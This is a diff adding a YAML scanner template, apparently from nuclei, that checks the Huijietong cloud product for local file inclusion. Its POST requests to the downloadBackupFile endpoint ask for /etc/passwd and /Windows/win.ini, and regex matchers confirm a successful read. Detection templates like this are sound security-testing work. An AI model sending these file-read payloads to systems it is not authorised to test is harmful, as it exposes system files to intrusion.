@@ -1,0 +1,32 @@
+id: huijietong-cloud-fileread
+name: Huijietong - Local File Inclusion
+author: princechaddha,ritikchaddha
+severity: high
+description: Huijietong is vulnerable to local file inclusion.
+tags:
+- huijietong
+- lfi
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /fileDownload?action=downloadBackupFile
+  body: fullPath=/etc/passwd
+  redirects: false
+- method: POST
+  path:
+  - /fileDownload?action=downloadBackupFile
+  body: fullPath=/Windows/win.ini
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+    - (?-ms:\[(font|extension|file)s\])
+  - type: status
+    status:
+    - 200
